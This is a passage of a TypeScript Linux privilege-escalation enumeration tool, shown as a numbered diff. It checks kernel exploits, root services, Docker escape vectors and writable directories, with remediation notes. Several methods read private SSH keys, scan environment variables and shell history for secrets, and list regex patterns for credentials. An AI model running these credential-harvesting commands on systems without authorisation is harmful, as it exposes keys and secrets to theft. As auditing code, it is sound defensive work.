+  1443→        riskScore: 60
+  1444→      });
+  1445→    }
+  1446→
+  1447→    return checks;
+  1448→  }
+  1449→
+  1450→  /**
+  1451→   * Checks kernel version for known exploits using REAL uname command
+  1452→   */
+  1453→  private checkKernelVersion(): PrivilegeEscalationCheck[] {
+  1454→    const checks: PrivilegeEscalationCheck[] = [];
+  1455→
+  1456→    // Get REAL kernel version
+  1457→    const kernelVersion = this.execCommand('uname -r').output;
+  1458→    const kernelFull = this.execCommand('uname -a').output;
+  1459→    const procVersion = this.execCommand('cat /proc/version 2>/dev/null').output;
+  1460→
+  1461→    // Match against known exploits database
+  1462→    const matchingExploits = KERNEL_EXPLOITS.filter(exploit =>
+  1463→      exploit.versions.some(regex => regex.test(kernelVersion))
+  1464→    ).map(exploit => ({
+  1465→      ...exploit,
+  1466→      applicable: true,
+  1467→      exploitDbLink: `https://www.exploit-db.com/search?cwe=&platform=linux&type=local&author=&port=&os=&version=${kernelVersion}`
+  1468→    }));
+  1469→
+  1470→    // Sort by severity
+  1471→    const sortedExploits = [...matchingExploits].sort((a, b) => {
+  1472→      const severityOrder = { critical: 0, high: 1, medium: 2 };
+  1473→      return severityOrder[a.severity] - severityOrder[b.severity];
+  1474→    });
+  1475→
+  1476→    // Calculate risk score
+  1477→    const criticalCount = matchingExploits.filter(e => e.severity === 'critical').length;
+  1478→    const riskScore = Math.min(100, criticalCount * 30 + matchingExploits.filter(e => e.severity === 'high').length * 15);
+  1479→
+  1480→    checks.push({
+  1481→      id: 'kernel-version',
+  1482→      name: 'Kernel Version & Exploit Mapping (Real)',
+  1483→      description: 'Real kernel version detection with comprehensive exploit database matching',
+  1484→      severity: criticalCount > 0 ? 'critical' : (matchingExploits.length > 0 ? 'high' : 'info'),
+  1485→      category: 'kernel',
+  1486→      command: 'uname -r; uname -a; cat /proc/version',
+  1487→      result: `Kernel: ${kernelVersion}\nFull: ${kernelFull}`,
+  1488→      found: matchingExploits.length > 0,
+  1489→      details: {
+  1490→        version: kernelVersion,
+  1491→        fullInfo: kernelFull,
+  1492→        procVersion: procVersion,
+  1493→        matchingExploits: sortedExploits,
+  1494→        totalMatching: matchingExploits.length,
+  1495→        criticalExploits: criticalCount,
+  1496→        recommendedAction: criticalCount > 0 
+  1497→          ? 'URGENT: Update kernel immediately or apply mitigations' 
+  1498→          : matchingExploits.length > 0 
+  1499→            ? 'Consider updating kernel to patch known vulnerabilities'
+  1500→            : 'No known exploits for this kernel version'
+  1501→      },
+  1502→      remediation: 'Update kernel to latest stable version: apt upgrade linux-image-* / yum update kernel',
+  1503→      references: ['https://www.kernel.org/', 'https://exploit-db.com/', 'https://www.cvedetails.com/'],
+  1504→      riskScore,
+  1505→      executionTimeMs: 0
+  1506→    });
+  1507→
+  1508→    return checks;
+  1509→  }
+  1510→
+  1511→  /**
+  1512→   * Detects services running as root using REAL ps and ss commands
+  1513→   */
+  1514→  private checkRunningServices(): PrivilegeEscalationCheck[] {
+  1515→    const checks: PrivilegeEscalationCheck[] = [];
+  1516→
+  1517→    // Get REAL processes running as root
+  1518→    const rootProcesses = this.execCommand('ps aux | grep -E "^root" | grep -v grep');
+  1519→    
+  1520→    // Get REAL listening ports with PIDs
+  1521→    const listeningPorts = this.execCommand('ss -tlnp 2>/dev/null || netstat -tlnp 2>/dev/null');
+  1522→
+  1523→    // Identify interesting/exploitable services
+  1524→    const servicePattern = /(nginx|apache|httpd|mysql|postgres|redis|mongodb|docker|sshd|ftp|tomcat|node|python|java|spring|rails|django|flask|express|gunicorn|uwsgi|php-fpm|memcached|elasticsearch|rabbitmq|zookeeper|kafka|consul|vault|etcd|minio)/gi;
+  1525→    const interestingServices = [...new Set(rootProcesses.output.match(servicePattern) || [])];
+  1526→
+  1527→    // Check for services with known vulnerabilities
+  1528→    const serviceVersions: Record<string, string> = {};
+  1529→    for (const service of interestingServices.slice(0, 5)) {
+  1530→      const versionCmd = `${service} -v 2>/dev/null || ${service} --version 2>/dev/null`;
+  1531→      serviceVersions[service] = this.execCommand(versionCmd).output.split('\n')[0];
+  1532→    }
+  1533→
+  1534→    const riskScore = interestingServices.length > 10 ? 70 : (interestingServices.length > 5 ? 50 : (interestingServices.length > 0 ? 30 : 0));
+  1535→
+  1536→    checks.push({
+  1537→      id: 'root-services',
+  1538→      name: 'Services Running as Root (Real Detection)',
+  1539→      description: 'Real service detection using ps aux and ss -tlnp commands',
+  1540→      severity: interestingServices.length > 10 ? 'critical' : (interestingServices.length > 5 ? 'high' : (interestingServices.length > 0 ? 'medium' : 'info')),
+  1541→      category: 'services',
+  1542→      command: 'ps aux | grep "^root"; ss -tlnp',
+  1543→      result: `Root processes count: ${rootProcesses.output.split('\n').filter(l => l).length}\nListening ports:\n${listeningPorts.output.substring(0, 1000)}`,
+  1544→      found: rootProcesses.output.length > 0,
+  1545→      details: {
+  1546→        rootProcessCount: rootProcesses.output.split('\n').filter(l => l).length,
+  1547→        interestingServices,
+  1548→        serviceVersions,
+  1549→        listeningPorts: listeningPorts.output,
+  1550→        fullRootProcesses: rootProcesses.output.substring(0, 2000)
+  1551→      },
+  1552→      remediation: 'Run services with minimal privileges using dedicated non-root users. Use containers for isolation.',
+  1553→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation'],
+  1554→      riskScore,
+  1555→      executionTimeMs: rootProcesses.executionTimeMs + listeningPorts.executionTimeMs
+  1556→    });
+  1557→
+  1558→    return checks;
+  1559→  }
+  1560→
+  1561→  /**
+  1562→   * Checks Docker security configuration using REAL commands
+  1563→   */
+  1564→  private checkDockerSecurity(): PrivilegeEscalationCheck[] {
+  1565→    const checks: PrivilegeEscalationCheck[] = [];
+  1566→
+  1567→    // Check if we're in Docker using REAL file check
+  1568→    const dockerEnvCheck = this.execCommand('cat /.dockerenv 2>/dev/null && echo "IN_DOCKER" || echo "NOT_IN_DOCKER"');
+  1569→    const inDocker = dockerEnvCheck.output.includes('IN_DOCKER');
+  1570→    
+  1571→    // Check docker group membership using REAL groups command
+  1572→    const groupsResult = this.execCommand('groups');
+  1573→    const dockerGroup = groupsResult.output.includes('docker');
+  1574→
+  1575→    // Check for Docker socket access using REAL stat
+  1576→    const socketCheck = this.execCommand('ls -la /var/run/docker.sock 2>&1');
+  1577→    const dockerSocketAccessible = socketCheck.output.includes('/var/run/docker.sock');
+  1578→
+  1579→    // Get container info if in Docker
+  1580→    let containerInfo: Record<string, string> = {};
+  1581→    if (inDocker) {
+  1582→      const procStatus = this.execCommand('cat /proc/1/status 2>/dev/null | head -30');
+  1583→      const capabilities = this.execCommand('capsh --print 2>/dev/null || cat /proc/1/status 2>/dev/null | grep Cap');
+  1584→      const seccomp = this.execCommand('grep Seccomp /proc/1/status 2>/dev/null');
+  1585→      const apparmor = this.execCommand('cat /proc/1/attr/current 2>/dev/null');
+  1586→      
+  1587→      containerInfo = {
+  1588→        procStatus: procStatus.output.substring(0, 500),
+  1589→        capabilities: capabilities.output.substring(0, 500),
+  1590→        seccomp: seccomp.output,
+  1591→        appArmor: apparmor.output
+  1592→      };
+  1593→    }
+  1594→
+  1595→    // Check Docker version if accessible
+  1596→    const dockerVersion = dockerSocketAccessible || dockerGroup 
+  1597→      ? this.execCommand('docker version 2>/dev/null | head -5').output 
+  1598→      : '';
+  1599→
+  1600→    // Build escape vectors
+  1601→    const escapeVectors: string[] = [];
+  1602→    if (inDocker) escapeVectors.push('Container breakout via vulnerable kernel/config');
+  1603→    if (dockerGroup) escapeVectors.push('Docker socket access -> Container as root');
+  1604→    if (dockerSocketAccessible) escapeVectors.push('Docker socket access -> Full host root');
+  1605→    
+  1606→    // Check for --privileged mode indicators
+  1607→    const privilegedIndicators = this.execCommand(
+  1608→      'cat /proc/1/status 2>/dev/null | grep -E "Cap|(NoNewPrivs)"'
+  1609→    ).output;
+  1610→    const likelyPrivileged = /ffffffffffffffff|0000003fffffffff/.test(privilegedIndicators);
+  1611→
+  1612→    if (likelyPrivileged) {
+  1613→      escapeVectors.push('Likely running in privileged mode (--privileged)');
+  1614→    }
+  1615→
+  1616→    const riskScore = dockerSocketAccessible ? 100 : (likelyPrivileged ? 95 : (inDocker ? 70 : (dockerGroup ? 80 : 0)));
+  1617→
+  1618→    checks.push({
+  1619→      id: 'docker-security',
+  1620→      name: 'Docker Security Assessment (Real)',
+  1621→      description: 'Real Docker/container security assessment using system commands',
+  1622→      severity: dockerSocketAccessible ? 'critical' : (likelyPrivileged ? 'critical' : (inDocker || dockerGroup ? 'high' : 'info')),
+  1623→      category: 'docker',
+  1624→      command: 'cat /.dockerenv 2>/dev/null; groups; ls -la /var/run/docker.sock 2>/dev/null; cat /proc/1/status 2>/dev/null | head -20',
+  1625→      result: JSON.stringify({
+  1626→        inContainer: inDocker,
+  1627→        inDockerGroup: dockerGroup,
+  1628→        dockerSocketAccessible,
+  1629→        likelyPrivileged,
+  1630→        dockerVersion: dockerVersion.substring(0, 200),
+  1631→        containerInfo
+  1632→      }, null, 2),
+  1633→      found: inDocker || dockerGroup || dockerSocketAccessible,
+  1634→      details: {
+  1635→        inContainer: inDocker,
+  1636→        inDockerGroup: dockerGroup,
+  1637→        dockerSocketAccessible,
+  1638→        likelyPrivileged,
+  1639→        containerInfo,
+  1640→        escapeVectors,
+  1641→        dockerVersion,
+  1642→        socketPermissions: socketCheck.output
+  1643→      },
+  1644→      remediation: inDocker 
+  1645→        ? 'Ensure container is NOT privileged, no socket mount, no --security-opt privileged. Enable seccomp/AppArmor.'
+  1646→        : 'Restrict docker group membership. Secure docker socket permissions (root:docker 660).',
+  1647→      references: [
+  1648→        'https://book.hacktricks.xyz/linux-hardening/privilege-escalation/docker-security',
+  1649→        'https://fosterelli.co/privilege-escalation-via-docker/',
+  1650→        'https://docs.docker.com/engine/security/security/'
+  1651→      ],
+  1652→      riskScore,
+  1653→      executionTimeMs: dockerEnvCheck.executionTimeMs + groupsResult.executionTimeMs
+  1654→    });
+  1655→
+  1656→    return checks;
+  1657→  }
+  1658→
+  1659→  /**
+  1660→   * Discovers SSH keys using REAL find and read commands
+  1661→   */
+  1662→  private checkSSHKeys(): PrivilegeEscalationCheck[] {
+  1663→    const checks: PrivilegeEscalationCheck[] = [];
+  1664→
+  1665→    // Find SSH keys using REAL find command
+  1666→    const sshKeySearch = this.execCommand(
+  1667→      'find / -name "id_rsa*" -o -name "id_dsa*" -o -name "id_ecdsa*" -o -name "id_ed25519*" -o -name "*.pem" -o -name "authorized_keys" 2>/dev/null | head -30'
+  1668→    );
+  1669→
+  1670→    const foundKeyPaths = sshKeySearch.output.split('\n').filter(p => p.trim());
+  1671→
+  1672→    // Read key contents (first 100 chars for identification)
+  1673→    const keyContents: Record<string, string> = {};
+  1674→    const unencryptedKeys: string[] = [];
+  1675→
+  1676→    for (const path of foundKeyPaths.slice(0, 10)) {
+  1677→      const content = this.execCommand(`cat "${path}" 2>/dev/null | head -3`).output;
+  1678→      if (content) {
+  1679→        keyContents[path] = content.substring(0, 150) + (content.length > 150 ? '...' : '');
+  1680→        
+  1681→        // Check for unencrypted private keys
+  1682→        if (/PRIVATE KEY/.test(content) && !/ENCRYPTED/.test(content)) {
+  1683→          unencryptedKeys.push(path);
+  1684→        }
+  1685→      }
+  1686→    }
+  1687→
+  1688→    // Check authorized_keys for weak configurations
+  1689→    const authKeysContents: Record<string, string> = {};
+  1690→    for (const path of foundKeyPaths.filter(p => p.includes('authorized_keys'))) {
+  1691→      authKeysContents[path] = this.execCommand(`cat "${path}" 2>/dev/null`).output.substring(0, 500);
+  1692→    }
+  1693→
+  1694→    const riskScore = unencryptedKeys.length > 0 ? 85 : (foundKeyPaths.length > 0 ? 50 : 0);
+  1695→
+  1696→    checks.push({
+  1697→      id: 'ssh-keys',
+  1698→      name: 'SSH Key Discovery (Real Scan)',
+  1699→      description: 'Real SSH key discovery using find command with content analysis',
+  1700→      severity: unencryptedKeys.length > 0 ? 'critical' : (foundKeyPaths.length > 0 ? 'high' : 'info'),
+  1701→      category: 'ssh',
+  1702→      command: 'find / -name "id_rsa*" -o -name "id_dsa*" -o -name "*.pem" 2>/dev/null | head -30',
+  1703→      result: `Found ${foundKeyPaths.length} SSH key files, ${unencryptedKeys.length} unencrypted`,
+  1704→      found: foundKeyPaths.length > 0,
+  1705→      details: {
+  1706→        foundKeys: foundKeyPaths,
+  1707→        keyContents,
+  1708→        unencryptedPrivateKeys: unencryptedKeys,
+  1709→        authorizedKeysContents: authKeysContents,
+  1710→        totalKeys: foundKeyPaths.length
+  1711→      },
+  1712→      remediation: unencryptedKeys.length > 0 
+  1713→        ? 'CRITICAL: Unencrypted private keys found! Revoke and regenerate with strong passphrases.'
+  1714→        : 'Use passphrase-protected SSH keys (ssh-keygen -b 4096 -f key). Never store unencrypted private keys.',
+  1715→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#ssh-keys'],
+  1716→      riskScore,
+  1717→      executionTimeMs: sshKeySearch.executionTimeMs
+  1718→    });
+  1719→
+  1720→    return checks;
+  1721→  }
+  1722→
+  1723→  /**
+  1724→   * Inspects environment variables for credentials using REAL env command
+  1725→   */
+  1726→  private checkEnvironmentVariables(): PrivilegeEscalationCheck[] {
+  1727→    const checks: PrivilegeEscalationCheck[] = [];
+  1728→
+  1729→    // Get REAL environment variables
+  1730→    const envResult = this.execCommand('env | sort');
+  1731→    const procEnviron = this.execCommand('cat /proc/self/environ 2>/dev/null | tr "\\0" "\\n" | sort');
+  1732→
+  1733→    // Patterns for secrets in environment
+  1734→    const secretPatterns = [
+  1735→      { pattern: /AWS_ACCESS_KEY_ID/i, name: 'AWS Access Key', regex: /AWS_ACCESS_KEY_ID=[^\s]*/ },
+  1736→      { pattern: /AWS_SECRET_ACCESS_KEY/i, name: 'AWS Secret Key', regex: /AWS_SECRET_ACCESS_KEY=[^\s]*/ },
+  1737→      { pattern: /AWS_SESSION_TOKEN/i, name: 'AWS Session Token', regex: /AWS_SESSION_TOKEN=[^\s]*/ },
+  1738→      { pattern: /AWS_[A-Z]+_KEY/i, name: 'AWS Key Variant', regex: /AWS_[A-Z]+_KEY=[^\s]*/ },
+  1739→      { pattern: /AZURE_.+/i, name: 'Azure Credentials', regex: /AZURE_[A-Z_]+=[^\s]*/ },
+  1740→      { pattern: /GOOGLE_.+/i, name: 'Google Cloud Credentials', regex: /GOOGLE_[A-Z_]+=[^\s]*/ },
+  1741→      { pattern: /API[_-]?KEY/i, name: 'API Key', regex: /API[_-]?KEY[=_][^\s]*/i },
+  1742→      { pattern: /SECRET/i, name: 'Secret', regex: /SECRET[=_][^\s]*/i },
+  1743→      { pattern: /PASSWORD/i, name: 'Password', regex: /PASSWORD[=_][^\s]*/i },
+  1744→      { pattern: /PASSWD/i, name: 'Passwd', regex: /PASSWD[=_][^\s]*/i },
+  1745→      { pattern: /TOKEN/i, name: 'Token', regex: /TOKEN[=_][^\s]*/i },
+  1746→      { pattern: /PRIVATE_KEY/i, name: 'Private Key', regex: /PRIVATE_KEY[=_][^\s]*/i },
+  1747→      { pattern: /DATABASE_URL/i, name: 'Database URL', regex: /DATABASE_URL=[^\s]*/ },
+  1748→      { pattern: /DB_PASSWORD/i, name: 'DB Password', regex: /DB_PASSWORD[=_][^\s]*/i },
+  1749→      { pattern: /MONGO_URI|MONGODB_URI/i, name: 'MongoDB URI', regex: /MONGO(?:DB)?_URI=[^\s]*/i },
+  1750→      { pattern: /REDIS_URL/i, name: 'Redis URL', regex: /REDIS_URL=[^\s]*/i },
+  1751→      { pattern: /JWT_SECRET/i, name: 'JWT Secret', regex: /JWT_SECRET[=_][^\s]*/i },
+  1752→      { pattern: /ENCRYPTION_KEY/i, name: 'Encryption Key', regex: /ENCRYPTION_KEY[=_][^\s]*/i },
+  1753→      { pattern: /MASTER_KEY/i, name: 'Master Key', regex: /MASTER_KEY[=_][^\s]*/i },
+  1754→      { pattern: /CREDENTIAL/i, name: 'Credential', regex: /CREDENTIAL[=_][^\s]*/i }
+  1755→    ];
+  1756→
+  1757→    const foundSecrets: Array<{ key: string; valuePreview: string; type: string }> = [];
+  1758→    const envVars = envResult.output;
+  1759→
+  1760→    for (const secret of secretPatterns) {
+  1761→      const matches = envVars.match(secret.regex);
+  1762→      if (matches) {
+  1763→        for (const match of matches) {
+  1764→          const [key, ...valueParts] = match.split('=');
+  1765→          const value = valueParts.join('=');
+  1766→          foundSecrets.push({
+  1767→            key,
+  1768→            valuePreview: value.substring(0, 25) + (value.length > 25 ? '...' : ''),
+  1769→            type: secret.name
+  1770→          });
+  1771→        }
+  1772→      }
+  1773→    }
+  1774→
+  1775→    const riskScore = foundSecrets.length > 5 ? 95 : (foundSecrets.length > 2 ? 75 : (foundSecrets.length > 0 ? 50 : 0));
+  1776→
+  1777→    checks.push({
+  1778→      id: 'environment-secrets',
+  1779→      name: 'Environment Variable Inspection (Real)',
+  1780→      description: 'Real environment variable scanning for credentials using env command',
+  1781→      severity: foundSecrets.length > 5 ? 'critical' : (foundSecrets.length > 2 ? 'high' : (foundSecrets.length > 0 ? 'medium' : 'info')),
+  1782→      category: 'environment',
+  1783→      command: 'env | sort; cat /proc/self/environ 2>/dev/null | tr "\\0" "\\n"',
+  1784→      result: `Found ${foundSecrets.length} potential secrets in environment`,
+  1785→      found: foundSecrets.length > 0,
+  1786→      details: {
+  1787→        secrets: foundSecrets,
+  1788→        totalEnvVars: envResult.output.split('\n').length,
+  1789→        environPreview: procEnviron.output.substring(0, 3000)
+  1790→      },
+  1791→      remediation: 'Never store credentials in environment variables. Use vaults (HashiCorp Vault, AWS Secrets Manager) or encrypted secrets management.',
+  1792→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#environment-variables'],
+  1793→      riskScore,
+  1794→      executionTimeMs: envResult.executionTimeMs
+  1795→    });
+  1796→
+  1797→    return checks;
+  1798→  }
+  1799→
+  1800→  /**
+  1801→   * Analyzes history files using REAL cat command
+  1802→   */
+  1803→  private checkHistoryFiles(): PrivilegeEscalationCheck[] {
+  1804→    const checks: PrivilegeEscalationCheck[] = [];
+  1805→
+  1806→    const historyPaths = [
+  1807→      '~/.bash_history',
+  1808→      '~/.zsh_history',
+  1809→      '~/.history',
+  1810→      '~/.mysql_history',
+  1811→      '~/.psql_history',
+  1812→      '~/.rediscli_history',
+  1813→      '~/.sqlite_history',
+  1814→      '~/.python_history',
+  1815→      '~/.node_repl_history',
+  1816→      '/root/.bash_history',
+  1817→      '/home/*/.bash_history'
+  1818→    ];
+  1819→
+  1820→    const foundHistories: Array<{ path: string; size: number; lastModified: string; lastLines: string[] }> = [];
+  1821→    const interestingCommands: string[] = [];
+  1822→
+  1823→    // Patterns for interesting commands in history
+  1824→    const interestingPatterns = [
+  1825→      /password\s*[=:]\s*["'][^"']+["']/i,
+  1826→      /passwd\s/,
+  1827→      /sudo\s/,
+  1828→      /ssh\s.*@/,
+  1829→      /scp\s.*@/,
+  1830→      /sftp\s.*@/,
+  1831→      /curl\s.*(-d|--data).*token/i,
+  1832→      /wget\s.*password/i,
+  1833→      /api[_-]?key/i,
+  1834→      /secret/i,
+  1835→      /mysql\s.*-p/i,
+  1836→      /psql\s.*-U/i,
+  1837→      /pg_dump\s.*-U/i,
+  1838→      /redis-cli\s.*-a/i,
+  1839→      /aws\s.*(access|key|secret|configure)/i,
+  1840→      /gcloud\s.*auth/i,
+  1841→      /kubectl\s.*token/i,
+  1842→      /openssl\s/i,
+  1843→      /base64\s-d/i,
+  1844→      /chmod\s.*777/,
+  1845→      /chown\s/,
+  1846→      /export\s.*=/,
+  1847→      /eval\s/
+  1848→    ];
+  1849→
+  1850→    for (const path of historyPaths) {
+  1851→      if (path.includes('*')) continue; // Skip glob patterns
+  1852→      
+  1853→      const expandedPath = path.replace('~', process.env.HOME || '/root');
+  1854→      
+  1855→      // Check if file exists using REAL test command
+  1856→      const existsCheck = this.execCommand(`test -f "${expandedPath}" && echo "EXISTS" || echo "NOT_EXISTS"`);
+  1857→      if (!existsCheck.output.includes('EXISTS')) continue;
+  1858→
+  1859→      // Get file stats
+  1860→      const statResult = this.execCommand(`ls -la "${expandedPath}" 2>/dev/null && wc -l "${expandedPath}" 2>/dev/null`);
+  1861→      
+  1862→      // Read last lines using REAL tail command
+  1863→      const lastLines = this.execCommand(`tail -50 "${expandedPath}" 2>/dev/null`).output;
+  1864→      const lines = lastLines.split('\n').filter(l => l.trim());
+  1865→
+  1866→      if (lines.length > 0) {
+  1867→        foundHistories.push({
+  1868→          path,
+  1869→          size: parseInt(statResult.output.match(/\d+/)?.[0] || '0', 10),
+  1870→          lastModified: statResult.output.split(/\s+/)[5] || 'unknown',
+  1871→          lastLines: lines.slice(-10)
+  1872→        });
+  1873→
+  1874→        // Search for interesting commands
+  1875→        for (const line of lines) {
+  1876→          for (const pattern of interestingPatterns) {
+  1877→            if (pattern.test(line)) {
+  1878→              interestingCommands.push(line.trim().substring(0, 120));
+  1879→              break;
+  1880→            }
+  1881→          }
+  1882→        }
+  1883→      }
+  1884→    }
+  1885→
+  1886→    const uniqueCommands = [...new Set(interestingCommands)];
+  1887→    const riskScore = uniqueCommands.length > 10 ? 80 : (uniqueCommands.length > 5 ? 60 : (uniqueCommands.length > 0 ? 40 : (foundHistories.length > 0 ? 20 : 0)));
+  1888→
+  1889→    checks.push({
+  1890→      id: 'history-files',
+  1891→      name: 'History File Analysis (Real)',
+  1892→      description: 'Real history file analysis using cat/tail commands for credential discovery',
+  1893→      severity: uniqueCommands.length > 10 ? 'critical' : (uniqueCommands.length > 5 ? 'high' : (foundHistories.length > 0 ? 'medium' : 'info')),
+  1894→      category: 'history',
+  1895→      command: 'cat ~/.bash_history ~/.zsh_history ~/.mysql_history 2>/dev/null | tail -100',
+  1896→      result: `Found ${foundHistories.length} history files, ${uniqueCommands.length} interesting commands`,
+  1897→      found: foundHistories.length > 0 || uniqueCommands.length > 0,
+  1898→      details: {
+  1899→        histories: foundHistories,
+  1900→        interestingCommands: uniqueCommands.slice(0, 50),
+  1901→        totalInterestingCommands: uniqueCommands.length
+  1902→      },
+  1903→      remediation: 'Clear history after sensitive operations: history -c. Use HISTCONTROL=ignorespace and HISTSIZE=0 for sensitive sessions.',
+  1904→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#bash-history'],
+  1905→      riskScore
+  1906→    });
+  1907→
+  1908→    return checks;
+  1909→  }
+  1910→
+  1911→  /**
+  1912→   * Checks for writable system directories using REAL find command
+  1913→   */
+  1914→  private checkWritableDirectories(): PrivilegeEscalationCheck[] {
+  1915→    const checks: PrivilegeEscalationCheck[] = [];
+  1916→
+  1917→    const criticalDirectories = [
+  1918→      '/usr/local/bin',
+  1919→      '/usr/bin',
+  1920→      '/usr/sbin',
+  1921→      '/bin',
+  1922→      '/sbin',
+  1923→      '/etc/init.d',
+  1924→      '/etc/systemd/system',
+  1925→      '/lib',
+  1926→      '/lib64',
+  1927→      '/tmp',
+  1928→      '/var/tmp',
+  1929→      '/dev/shm',
+  1930→      '/opt',
+  1931→      '/srv'
+  1932→    ];
+  1933→
+  1934→    // Find writable directories using REAL find command
+  1935→    const writableFind = this.execCommand(
+  1936→      `find ${criticalDirectories.join(' ')} -writable -type d 2>/dev/null | head -20`
+  1937→    );
+  1938→
+  1939→    const writableDirsRaw = writableFind.output.split('\n').filter(d => d.trim());
+  1940→    
+  1941→    // Get detailed info on each writable dir
+  1942→    const writableDirsDetailed: Array<{ path: string; permissions: string; owner: string; reason: string }> = [];
+  1943→    
+  1944→    for (const dir of writableDirsRaw) {
+  1945→      const detail = this.execCommand(`ls -ld "${dir}" 2>/dev/null`).output;
+  1946→      const parts = detail.split(/\s+/);
+  1947→      writableDirsDetailed.push({
+  1948→        path: dir,
+  1949→        permissions: parts[0] || 'unknown',
+  1950→        owner: `${parts[2]}:${parts[3]}` || 'unknown',
+  1951→        reason: parts[0]?.includes('w') ? 'World writable' : 'Group writable'
+  1952→      });
+  1953→    }
+  1954→
+  1955→    // Check for PATH directories that are writable
+  1956→    const pathDirs = this.execCommand('echo $PATH | tr ":" "\n"').output.split('\n');
+  1957→    const writablePathDirs = pathDirs.filter(dir => {
+  1958→      const check = this.execCommand(`test -w "${dir}" 2>/dev/null && echo "YES" || echo "NO"`).output;
+  1959→      return check === 'YES';
+  1960→    });
+  1961→
+  1962→    const hasCriticalWritable = writableDirsDetailed.some(d => 
+  1963→      ['/usr/local/bin', '/usr/bin', '/bin'].includes(d.path)
+  1964→    );
+  1965→
+  1966→    const riskScore = hasCriticalWritable ? 100 : (writableDirsDetailed.length > 5 ? 70 : (writableDirsDetailed.length > 0 ? 50 : 0));
+  1967→
+  1968→    checks.push({
+  1969→      id: 'writable-directories',
+  1970→      name: 'Writable System Directories (Real)',
+  1971→      description: 'Real writable directory detection using find -writable command',
+  1972→      severity: hasCriticalWritable ? 'critical' : (writableDirsDetailed.length > 0 ? 'high' : 'info'),
+  1973→      category: 'storage',
+  1974→      command: `find ${criticalDirectories.join(' ')} -writable -type d 2>/dev/null | head -20`,
+  1975→      result: `Found ${writableDirsDetailed.length} writable directories`,
+  1976→      found: writableDirsDetailed.length > 0,
+  1977→      details: {
+  1978→        writableDirectories: writableDirsDetailed,
+  1979→        writablePathDirs,
+  1980→        totalWritable: writableDirsDetailed.length
+  1981→      },
+  1982→      remediation: hasCriticalWritable 
+  1983→        ? 'CRITICAL: Fix permissions on critical PATH directories immediately!'
+  1984→        : 'Remove write permissions from system directories. Use sticky bit on /tmp: chmod +t /tmp.',
+  1985→      references: ['https://book.hacktricks.xyz/linux-hardening/privilege-escalation#writable-directories'],
+  1986→      riskScore,
+  1987→      executionTimeMs: writableFind.executionTimeMs
+  1988→    });
+  1989→
+  1990→    return checks;
+  1991→  }
+  1992→
+  1993→  /**
+  1994→   * Finds world-writable files owned by root using REAL find command
+  1995→   */
+  1996→  private checkWorldWritableRootFiles(): PrivilegeEscalationCheck[] {
+  1997→    const checks: PrivilegeEscalationCheck[] = [];
+  1998→
+  1999→    // Execute REAL find command
+  2000→    const worldWritableResult = this.execCommand(
+
+[showing lines 1-2000 of 2749; use offset=2001 with limit to continue reading]
